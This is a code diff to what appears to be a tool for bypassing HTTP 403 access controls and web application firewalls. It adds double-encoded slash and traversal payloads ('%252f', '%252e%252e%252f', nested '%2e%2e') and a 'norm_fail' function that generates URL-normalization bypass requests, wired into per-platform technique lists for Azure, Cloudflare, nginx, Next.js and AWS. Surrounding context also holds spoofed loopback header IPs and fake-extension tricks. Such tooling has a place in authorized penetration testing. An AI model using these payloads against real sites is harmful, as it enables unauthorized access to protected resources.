@@ -55,8 +55,16 @@ HEADER_IP = [
 IP_VALUES = ["127.0.0.1", "localhost", "::1"]
 FAKE_EXT = [".js", ".css", ".json", ";.js", ";.css"]
 AZURE_QUERY = ["?x=.js", "?x=.css", "?.js"]
-END_SUFFIX = ["/", "/.", "/./", "/..;/", "%2f", "%00", "..;"]
-MID_INSERT = ["/%2e/", "/./", "/;/", "/..;/"]
+END_SUFFIX = [
+    "/", "/.", "/./", "/..;/", "%2f", "%00", "..;",
+    "%252f",           # double-encoded slash (WAF norm fail)
+    "%252e%252e%252f", # double-encoded ../
+]
+MID_INSERT = [
+    "/%2e/", "/./", "/;/", "/..;/",
+    "/%2e%2e/",        # nested traversal
+    "/%252e%252e/",    # double-encoded nested
+]
 
 
 def _norm_url(u: str) -> str:
@@ -281,13 +289,27 @@ def gen_techniques(url: str, tech: str) -> List[Tuple[str, str, Dict[str, str], 
             new_path = "/".join(segs[:-1] + [enc])
             add("char-encode", "GET", f"{parsed.scheme}://{parsed.netloc}/{new_path.lstrip('/')}", None)
 
+    def norm_fail():
+        """WAF URL-normalization failures (double encoding + nested paths)."""
+        segs = [s for s in path.split("/") if s]
+        if len(segs) < 1:
+            return
+        prefix = "/" + "/".join(segs[:-1]) if len(segs) > 1 else ""
+        last = segs[-1]
+        host_base = f"{parsed.scheme}://{parsed.netloc}"
+        add("norm-nested", "GET", f"{host_base}{prefix}/%2e%2e/%2e%2e/{last}", None)
+        add("norm-dblenc", "GET", f"{host_base}{prefix}/%252e%252e/{last}", None)
+        if len(segs) >= 2:
+            mid = "/".join(segs[:-1])
+            add("norm-dblslash", "GET", f"{host_base}/{mid}%252f{last}", None)
+
     order = {
-        "azure": [azure_q, header_ip, header_rewrite, endpaths, fake_ext, char_encode],
-        "cloudflare": [fake_ext, char_encode, endpaths, header_rewrite, midpaths],
-        "nginx": [midpaths, endpaths, header_rewrite, char_encode, case_mix, methods],
-        "nextjs": [header_rewrite, methods, case_mix, endpaths, fake_ext],
-        "unknown": [header_rewrite, methods, case_mix, endpaths, fake_ext, header_ip, midpaths, char_encode],
-        "aws": [header_rewrite, header_ip, endpaths, fake_ext],
+        "azure": [azure_q, header_ip, header_rewrite, endpaths, fake_ext, char_encode, norm_fail],
+        "cloudflare": [fake_ext, char_encode, endpaths, header_rewrite, midpaths, norm_fail],
+        "nginx": [midpaths, endpaths, header_rewrite, char_encode, case_mix, methods, norm_fail],
+        "nextjs": [header_rewrite, methods, case_mix, endpaths, fake_ext, norm_fail],
+        "unknown": [header_rewrite, methods, case_mix, endpaths, fake_ext, header_ip, midpaths, char_encode, norm_fail],
+        "aws": [header_rewrite, header_ip, endpaths, fake_ext, norm_fail],
     }.get(tech, None) or [
         header_rewrite, methods, case_mix, endpaths, fake_ext, header_ip, midpaths, char_encode
     ]
